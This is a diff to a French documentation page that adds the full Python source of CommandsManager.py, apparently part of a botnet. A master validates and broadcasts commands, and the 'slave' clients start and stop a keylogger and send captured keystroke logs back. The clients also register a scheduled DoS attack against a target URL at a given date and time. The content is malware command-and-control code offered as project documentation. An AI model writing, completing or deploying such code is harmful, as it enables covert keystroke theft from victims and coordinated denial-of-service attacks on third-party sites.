@@ -2,6 +2,118 @@
 
 Ce fichier regroupe toutes les fonctions et méthodes ayant un lien avec la gestion de commande
 
+La totalité du fichier CommandsManager.py:
+
+<details>
+
+<summary>CommandsManager.py</summary>
+
+```python
+import datetime
+
+import requests
+
+import Common
+from managers import LogManager, DOSManager, ConfigManager
+from objects import Connection
+
+
+# Checks if the command sent by the server is valid
+def is_valid(msg):
+    valid = True
+
+    if not (msg.startswith('start log') or msg.startswith('stop log') or msg.startswith('send log')
+            or msg.startswith('dos') or msg.startswith('reload')):
+        print("Unknown command")
+        valid = False
+
+    return valid
+
+
+# Check if the dos command is valid
+def is_dos_input(msg):
+    entry = msg.split(", ")
+    valid = True
+
+    if len(entry) < 1:
+        print("please specify the target url")
+        valid = False
+
+    if len(entry) < 2:
+        print("Please specify the datetime")
+        valid = False
+
+    try:
+        requests.get(entry[0])
+    except requests.exceptions.InvalidURL:
+        print("Invalid URL")
+        valid = False
+    except:
+        print("Unable to request url")
+
+    try:
+        datetime.datetime.strptime(entry[1], '%Y-%m-%d %H:%M')
+    except:
+        print("Please enter date time in the following format: <year>-<month>-<day> <hour>:<minute>")
+        valid = False
+
+    return valid
+
+
+# Function used by the server to read commands handled by the master
+def server_read_command(msg):
+    if msg == 'dos':
+        print("Please enter the target url and the datetime, separated by a comma:")
+        print("<url>, <year>-<month>-<day> <hour>:<minute>")
+        msg = str(input('*>'))
+
+        while not is_dos_input(msg):
+            msg = str(input('!>'))
+
+        print("Sending dos informations:", ("dos " + msg))
+        Connection.Connection.send_all("dos " + msg)
+
+    elif msg == 'reload':
+        ConfigManager.set_config()
+        print("Configuration reloaded")
+
+
+# Object used by slaves to read commands
+class CommandReader(object):
+
+    def __init__(self, server_socket, key_logger, com_manager):
+        self.socket = server_socket
+        self.key_logger = key_logger
+        self.hostname, self.ip = LogManager.get_data()
+        self.com_manager = com_manager
+
+    def client_read_command(self, msg):
+        if msg == 'start log':
+            self.com_manager.send_message("Starting log")
+            self.key_logger.start()
+            LogManager.save_host_log(self.socket)
+
+        elif msg == 'stop log':
+            self.com_manager.send_message("Stopping log")
+            self.key_logger.stop()
+
+        elif msg.startswith('send log'):
+            if len(msg.split()) > 2:
+                if Common.is_int(msg.split()[2]):
+                    self.com_manager.send_message("Sending logs...")
+                    LogManager.send_key_log(self.com_manager, int(msg.split()[2]))
+
+            else:
+                self.com_manager.send_message("Sending logs...")
+                LogManager.send_key_log(self.com_manager)
+
+        elif msg.startswith('dos') and len(msg) > 3:
+            DOSManager.register_dos(msg[4:])
+
+```
+
+</details>
+
 ***
 
 ### Fonctions
